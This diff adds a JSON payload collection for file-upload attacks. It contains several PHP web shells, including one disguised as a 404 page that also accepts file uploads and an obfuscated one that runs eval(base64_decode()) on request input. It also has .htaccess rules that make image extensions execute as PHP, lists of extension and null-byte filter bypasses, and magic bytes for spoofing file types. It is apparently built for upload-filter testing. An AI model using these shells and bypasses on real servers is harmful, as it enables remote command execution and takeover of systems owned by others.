@@ -1,0 +1,99 @@
+{
+  "shells": {
+    "basic": "<?php system($_GET['cmd']); ?>",
+    "advanced": "<?php\nif(isset($_REQUEST['cmd'])) {\n    echo \"<pre>\";\n    $cmd = ($_REQUEST['cmd']);\n    system($cmd);\n    echo \"</pre>\";\n    die;\n}\n?>",
+    "full_featured": "<?php\nerror_reporting(0);\necho \"<html><head><title>404 Not Found</title></head><body>\";\necho \"<h1>Not Found</h1><p>The requested URL was not found on this server.</p>\";\n\nif(isset($_GET['cmd']) || isset($_POST['cmd'])) {\n    $cmd = isset($_GET['cmd']) ? $_GET['cmd'] : $_POST['cmd'];\n    echo \"<pre>\";\n    system($cmd);\n    echo \"</pre>\";\n}\n\nif(isset($_FILES['file'])) {\n    move_uploaded_file($_FILES['file']['tmp_name'], $_FILES['file']['name']);\n    echo \"File uploaded: \" . $_FILES['file']['name'];\n}\n\necho \"</body></html>\";\n?>",
+    "obfuscated": "<?php\n$f = 's'.'y'.'s'.'t'.'e'.'m';\nif(isset($_GET['c'])) {\n    $f($_GET['c']);\n}\nif(isset($_GET['x'])) {\n    eval(base64_decode($_GET['x']));\n}\n?>"
+  },
+  "htaccess": {
+    "addhandler": "AddHandler application/x-httpd-php .pwn\nAddType application/x-httpd-php .pwn",
+    "sethandler": "<FilesMatch \"\\.pwn$\">\nSetHandler application/x-httpd-php\n</FilesMatch>",
+    "force_all": "<Files *>\nSetHandler application/x-httpd-php\n</Files>",
+    "specific_extension": "<Files \"*.shell\">\nSetHandler application/x-httpd-php\n</Files>",
+    "bypass_filtering": "AddType application/x-httpd-php .jpg .png .gif .txt .log"
+  },
+  "extensions": {
+    "php_alternatives": [
+      "phtml",
+      "php3",
+      "php4",
+      "php5",
+      "php7",
+      "phar",
+      "inc"
+    ],
+    "double_extensions": [
+      ".php.jpg",
+      ".php.png",
+      ".php.gif",
+      ".jpg.php",
+      ".php.test"
+    ],
+    "case_variations": [
+      ".PHp",
+      ".PhP",
+      ".pHp",
+      ".PHP",
+      ".Php"
+    ],
+    "special_chars": [
+      ".php.",
+      ".php ",
+      ".php:",
+      ".php;",
+      ".php/",
+      ".php\\"
+    ],
+    "null_byte": [
+      ".php%00.jpg",
+      ".php\\x00.jpg",
+      ".jpg%00.php"
+    ],
+    "url_encoded": [
+      ".php%2Ejpg",
+      ".%70hp",
+      ".ph%70"
+    ]
+  },
+  "magic_bytes": {
+    "jpeg": "\\xFF\\xD8\\xFF\\xE0",
+    "png": "\\x89PNG\\x0D\\x0A\\x1A\\x0A",
+    "gif87a": "GIF87a",
+    "gif89a": "GIF89a",
+    "pdf": "%PDF-1.4"
+  },
+  "content_types": {
+    "images": [
+      "image/jpeg",
+      "image/jpg",
+      "image/png",
+      "image/gif",
+      "image/bmp",
+      "image/webp"
+    ],
+    "documents": [
+      "application/pdf",
+      "application/msword",
+      "text/plain"
+    ],
+    "mixed": [
+      "multipart/form-data",
+      "application/octet-stream"
+    ]
+  },
+  "test_commands": {
+    "windows": [
+      "echo bypass_test_success",
+      "whoami",
+      "hostname",
+      "dir"
+    ],
+    "linux": [
+      "echo bypass_test_success",
+      "whoami",
+      "hostname",
+      "pwd",
+      "id"
+    ]
+  }
+}
